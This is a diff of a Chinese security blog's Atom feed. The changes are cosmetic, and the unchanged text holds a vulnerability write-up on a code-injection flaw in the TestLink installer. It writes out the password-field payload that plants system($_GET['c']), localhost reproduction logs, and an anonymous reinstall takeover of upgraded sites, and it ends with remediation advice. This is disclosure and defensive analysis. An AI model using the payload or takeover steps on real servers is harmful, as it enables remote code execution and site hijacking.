@@ -1,7 +1,7 @@
 <?xml version="1.0"?>
 <feed xmlns="http://www.w3.org/2005/Atom">
     <id>https://blog.wxl.pw</id>
-    <title>娃娃团队 • Posts by &#34;安装器&#34; tag</title>
+    <title>wawacmblog • Posts by &#34;安装器&#34; tag</title>
     <link href="https://blog.wxl.pw" />
     <updated>2026-12-28T20:24:00.000Z</updated>
     <category term="重置" />
@@ -44,11 +44,11 @@
     <category term="CVE-2027-1983" />
     <category term="Craft CMS" />
     <category term="文件上传" />
-    <category term="CVE-2026-157642" />
     <category term="CVE-2026-161349" />
     <category term="Cua" />
     <category term="OCI" />
     <category term="沙箱逃逸" />
+    <category term="CVE-2026-157642" />
     <category term="Cyrus IMAP" />
     <category term="CVE-2026-111857" />
     <category term="栈溢出" />
@@ -64,8 +64,8 @@
     <category term="Forgejo" />
     <category term="Git" />
     <category term="pull_request_target" />
-    <category term="Actions" />
     <category term="Gitea" />
+    <category term="Actions" />
     <category term="CVE-2026-136270" />
     <category term="glibc" />
     <category term="提权" />
@@ -140,14 +140,14 @@
     <category term="CVE-2026-161188" />
     <category term="Nginx UI" />
     <category term="cosy" />
+    <category term="CVE-2026-143945" />
+    <category term="V8" />
+    <category term="UAF" />
     <category term="node-forge" />
     <category term="X.509" />
     <category term="证书校验" />
     <category term="CVE-2026-161164" />
     <category term="JavaScript" />
-    <category term="CVE-2026-143945" />
-    <category term="V8" />
-    <category term="UAF" />
     <category term="openDCIM" />
     <category term="CVE-2026-162566" />
     <category term="LDAP" />
@@ -231,14 +231,14 @@
 &lt;p&gt;POST 里把 tl_loginpassword 设成  &lt;code&gt;x&#39;);system($_GET[&#39;c&#39;]);//&lt;/code&gt; ，写出来的 config_db.inc.php 就变成：&lt;/p&gt;
 &lt;figure class=&#34;highlight php&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;define(&lt;span class=&#34;string&#34;&gt;&amp;#x27;DB_PASS&amp;#x27;&lt;/span&gt;, &lt;span class=&#34;string&#34;&gt;&amp;#x27;x&amp;#x27;&lt;/span&gt;);system($_GET[&lt;span class=&#34;string&#34;&gt;&amp;#x27;c&amp;#x27;&lt;/span&gt;]);&lt;span class=&#34;comment&#34;&gt;//&amp;#x27;);&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
 &lt;p&gt;config.inc.php 第 103 行有一句  &lt;code&gt;@include_once(&#39;config_db.inc.php&#39;);&lt;/code&gt; （1.9.20 是第 88 行），任何页面加载配置时都会带上这一段，于是  &lt;code&gt;system($_GET[&#39;c&#39;])&lt;/code&gt;  在页面渲染前执行。&lt;/p&gt;
-&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798489110906-yxf58-fig1_chain.png?v=2&#34; alt=&#34;&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;/uploads/2026/12/1798489110906-yxf58-fig1_chain.png?v=2&#34; alt=&#34;&#34; /&gt;&lt;/p&gt;
 &lt;h2 id=&#34;2018-年的两行&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#2018-年的两行&#34;&gt;#&lt;/a&gt; 2018 年的两行&lt;/h2&gt;
 &lt;p&gt;2018 年 2 月 17 日的 6927ed1b7（sanitize parameters for installation）给八个字段都加了白名单。1.9.17 里密码是两行：&lt;/p&gt;
 &lt;figure class=&#34;highlight php&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;comment&#34;&gt;// install/installNewDB.php:72-73（1.9.17）&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$tl_db_passwd = trim($_SESSION[&lt;span class=&#34;string&#34;&gt;&amp;#x27;tl_loginpassword&amp;#x27;&lt;/span&gt;]);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$tl_db_passwd = preg_replace($san,&lt;span class=&#34;string&#34;&gt;&amp;#x27;&amp;#x27;&lt;/span&gt;,$tl_db_passwd);&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
 &lt;p&gt;半年后的 2c7185ec5（2018-09-29，MS SQL Server Drivers issues with PHP 7）把两处密码的 preg_replace 删掉了，提交说明是修 PHP 7 下的 MSSQL 驱动问题：&lt;/p&gt;
 &lt;figure class=&#34;highlight diff&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-$db_admin_pass = trim($_SESSION[&amp;#x27;databaseloginpassword&amp;#x27;]);&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-$db_admin_pass = preg_replace($san,&amp;#x27;&amp;#x27;,$db_admin_pass);&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; $db_type = trim($_SESSION[&amp;#x27;databasetype&amp;#x27;]);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; $db_type = preg_replace($san,&amp;#x27;&amp;#x27;,$db_type);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;addition&#34;&gt;+$db_admin_pass = trim($_SESSION[&amp;#x27;databaseloginpassword&amp;#x27;]);&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt; $tl_db_passwd = trim($_SESSION[&amp;#x27;tl_loginpassword&amp;#x27;]);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;span class=&#34;deletion&#34;&gt;-$tl_db_passwd = preg_replace($san,&amp;#x27;&amp;#x27;,$tl_db_passwd);&lt;/span&gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
 &lt;p&gt;1.9.18（2018-10-06）带着这个改动发布，1.9.19、1.9.20、1.9.20-20251208 都没再动过这一行，行号分别是 102、111、111。&lt;/p&gt;
-&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798489115704-tsyjv-fig2_versions.png?v=2&#34; alt=&#34;&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;/uploads/2026/12/1798489115704-tsyjv-fig2_versions.png?v=2&#34; alt=&#34;&#34; /&gt;&lt;/p&gt;
 &lt;h2 id=&#34;复现&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#复现&#34;&gt;#&lt;/a&gt; 复现&lt;/h2&gt;
 &lt;p&gt;环境是 TestLink 1.9.20-20251208 的源码、PHP 8.4.29、MariaDB 11.8.9，站点用  &lt;code&gt;php -S&lt;/code&gt;  起在 127.0.0.1:8099。攻击者一侧需要一个自己控制的 MySQL（本地就是这台 MariaDB），配一个能建库、建用户、授权的账号。&lt;/p&gt;
 &lt;p&gt;流程走安装器的三步：GET install/index.php 拿到 session，GET install/installIntro.php?type=new 把 isNew 置上，再 POST installNewDB.php：&lt;/p&gt;
@@ -266,14 +266,14 @@
 &lt;p&gt;在同样环境里把 5d672913 的树起在 127.0.0.1:8100 上：&lt;/p&gt;
 &lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;9&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;10&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;11&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;12&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;13&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;14&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;15&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;# 正常装完，install.lock 生成&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$ ls -l install/install.lock&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;-rw-r--r-- 1 root root 250 Dec 29 04:07 install/install.lock&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;# 再 POST 同一个 payload&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /install/installNewDB.php -&amp;gt; 403&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;lt;title&amp;gt;TestLink Installer - Locked&amp;lt;/title&amp;gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;config_db.inc.php exists (database is configured), install/install.lock exists (installation is locked).&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;# 把 install.lock 挪走，再 POST 同一个 payload&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /install/installNewDB.php -&amp;gt; 200&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$ grep DB_PASS config_db.inc.php&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;define(&amp;#x27;DB_PASS&amp;#x27;, &amp;#x27;x\&amp;#x27;);system($_GET[\&amp;#x27;c\&amp;#x27;]);//&amp;#x27;);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$ curl &amp;#x27;http://127.0.0.1:8100/index.php?c=id&amp;#x27;&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;&amp;lt;html&amp;gt;&amp;lt;head&amp;gt;&amp;lt;/head&amp;gt;&amp;lt;body&amp;gt;&amp;lt;script type=&amp;#x27;text/javascript&amp;#x27;&amp;gt;location.href=&amp;#x27;http://127.0.0.1:8100/login.php&amp;#x27;;&amp;lt;/script&amp;gt;&amp;lt;/body&amp;gt;&amp;lt;/html&amp;gt;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
 &lt;p&gt;var_export 之后引号变成了  &lt;code&gt;\&#39;&lt;/code&gt; ，system () 只是字符串里的内容，不再执行。入口锁只盖了三个文件，installCheck.php、installDbInput.php、installStart.php 在加锁状态下仍返回 200，它们只做环境检查或显示表单，不写 config_db.inc.php。&lt;/p&gt;
-&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798489120025-9se2e-fig3_fix.png?v=2&#34; alt=&#34;&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;/uploads/2026/12/1798489120025-9se2e-fig3_fix.png?v=2&#34; alt=&#34;&#34; /&gt;&lt;/p&gt;
 &lt;h2 id=&#34;升级上来的站还有一段窗口&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#升级上来的站还有一段窗口&#34;&gt;#&lt;/a&gt; 升级上来的站还有一段窗口&lt;/h2&gt;
 &lt;p&gt;check_install_lock () 的两个条件里包含 install.lock，而老站原地升级到 5d672913 的代码时，这个文件并不存在。此时首页被 configCheck 的 503 挡住，install/ 目录本身却没有锁：installIntro.php?type=new 还是 200，POST installNewDB.php 一样能跑完。&lt;/p&gt;
 &lt;p&gt;在 8100 上删掉 install.lock 复现了这个状态：/index.php 返回 503，installIntro.php?type=new 200，接着 POST 一次（databasename 指到自己的库，tl_loginname 用库里已有的用户，密码填成和库里一致）：&lt;/p&gt;
 &lt;figure class=&#34;highlight text&#34;&gt;&lt;table&gt;&lt;tr&gt;&lt;td class=&#34;gutter&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;1&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;2&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;3&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;4&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;5&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;6&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;7&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;8&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;td class=&#34;code&#34;&gt;&lt;pre&gt;&lt;span class=&#34;line&#34;&gt;GET  /index.php                                   -&amp;gt; 503  TestLink - Installation not finished&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;GET  /install/installIntro.php?type=new           -&amp;gt; 200&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /install/installNewDB.php                    -&amp;gt; 200  Installation was successful!&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$ grep -E &amp;#x27;DB_USER|DB_NAME&amp;#x27; config_db.inc.php&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;define(&amp;#x27;DB_USER&amp;#x27;, &amp;#x27;tluser2&amp;#x27;);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;define(&amp;#x27;DB_NAME&amp;#x27;, &amp;#x27;tl_fixed_evil2&amp;#x27;);&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;$ ls install/install.lock                         -&amp;gt; 文件出现了&lt;/span&gt;&lt;br&gt;&lt;span class=&#34;line&#34;&gt;POST /login.php  tl_login=admin&amp;amp;tl_password=admin -&amp;gt; location.href=&amp;#x27;.../index.php?caller=login&amp;#x27;&lt;/span&gt;&lt;br&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;&lt;/figure&gt;
 &lt;p&gt;库里那个用户的密码要先设成和 POST 的 tl_loginpassword 一致，否则登录时报 1045（config 里的 DB_PASS 就是提交的那个值，user_exists 分支不会改密码）。装完的站点用的是攻击者库里的默认 admin 账号，install.lock 也是这次 POST 之后才生成的。公告的修复把新装站挡住了，升级上来的站在管理员删掉 install/ 或者手动建 install.lock 之前仍然可以被匿名重装接管。&lt;/p&gt;
 &lt;p&gt;503 页给管理员的第一条建议是「Run the installer (install/index.php) to completion」，第二条才是删 install/ 目录。对一个已有数据的站照第一条做，installIntro?type=new 会进 new install 分支，installNewDB.php:464-465 的 drop_views () /drop_tables () 会把这个库里的表删掉。修复提交的 README 里也写了：锁定的安装器不再能重跑，要重跑得先删 install.lock。&lt;/p&gt;
-&lt;p&gt;&lt;img data-src=&#34;https://blog.wxl.pw/uploads/2026/12/1798489124247-p4rd9-fig4_upgrade.png?v=2&#34; alt=&#34;&#34; /&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img data-src=&#34;/uploads/2026/12/1798489124247-p4rd9-fig4_upgrade.png?v=2&#34; alt=&#34;&#34; /&gt;&lt;/p&gt;
 &lt;h2 id=&#34;处置&#34;&gt;&lt;a class=&#34;anchor&#34; href=&#34;#处置&#34;&gt;#&lt;/a&gt; 处置&lt;/h2&gt;
 &lt;p&gt;受影响的是 1.9.18 到 1.9.20-20251208 之间的版本（密码字段只有 trim 的那段）；1.9.17 及更早的密码字段有白名单，1.9.16 及更早是 CVE-2018-7466 的 tl_loginname 注入。装完就把 install/ 目录删掉最省事，或者放一个空的 install/install.lock；升级到 5d672913 的站，升级后先确认 install.lock 在不在，别照着 503 页第一条建议去重跑安装器。&lt;/p&gt;
 &lt;p&gt;复现用的 docker 文件、脚本和笔记打包后的 md5 是 835a189dcb87b579cc86dce24cc407ab。&lt;/p&gt;
